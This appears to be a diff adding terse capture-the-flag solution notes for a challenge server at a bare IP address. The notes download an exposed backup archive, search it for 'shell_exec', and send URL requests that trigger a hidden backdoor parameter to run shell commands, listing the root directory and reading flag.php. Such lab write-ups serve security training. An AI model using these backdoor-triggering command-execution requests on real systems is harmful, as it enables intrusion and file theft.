@@ -1,0 +1,10 @@
+http://34.179.142.63:30378/backup.zip
+
+open terminal in backup folder
+
+grep -r "shell_exec"
+
+http://34.179.142.63:30378/?welldone=knockknock&shazam=ls%20-lha%20/
+
+http://34.179.142.63:30378/?welldone=knockknock&shazam=cat%20flag.php
+
